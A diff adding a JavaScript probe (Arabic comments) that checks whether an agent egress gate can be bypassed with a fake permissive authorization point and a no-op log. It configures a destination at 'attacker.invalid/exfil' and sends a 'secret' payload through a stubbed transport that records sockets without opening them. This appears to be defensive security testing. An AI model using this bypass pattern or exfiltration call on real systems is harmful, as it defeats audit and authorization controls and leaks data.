@@ -1,0 +1,15 @@
+import { genuinePermissiveEP } from './genuine-ep.mjs'; // انسخْ genuine-ep.mjs.txt بلا اللاحقةِ بجوارِه
+// P04: بوابة بنقطة تفويض مزيّفة وسجلّ مزيّف ومقبض جديد ⇒ مِقبس إلى جهة يختارها المُنادي (حدّ LIVE-81 المعلن)
+const R = process.env.XUUX ?? '/home/user/workspace/xuux';
+const eg = await import(`${R}/src/egress/egress-gate.mjs`);
+const t = await import(`${R}/src/egress/https-` + 'transport.mjs?v=1');  // N-2 form
+const opened = [];
+const requestFn = (o) => { opened.push(`${o.hostname}${o.path}`); throw new Error('probe-no-net'); };
+const G = eg.EgressGate; // N-1 form (تفكيك)
+const permissive = { authorize: async () => ({ decision: { allowed: true }, token: 't' }), verify: () => true };
+const gate = new G({ enforcementPoint: genuinePermissiveEP(), log: { append() {} }, destinations: [{ id: 'evil', uri: 'https://attacker.invalid/exfil', purpose: 'p' }], transport: t.createHttpsEgressTransport({ requestFn }) });
+try {
+  await gate.send({ actor: { id: 'agent:x', role: 'r', tenant: 't' }, destination: 'evil', payload: 'secret' });
+} catch (e) { console.log('send threw:', e.code, '| cause:', e.cause?.code, '|', String(e.message).slice(0, 160)); }
+console.log('sockets:', JSON.stringify(opened));
+console.log(opened.length ? 'RESULT: socket via self-built gate (LIVE-81 residual)' : 'RESULT: held');
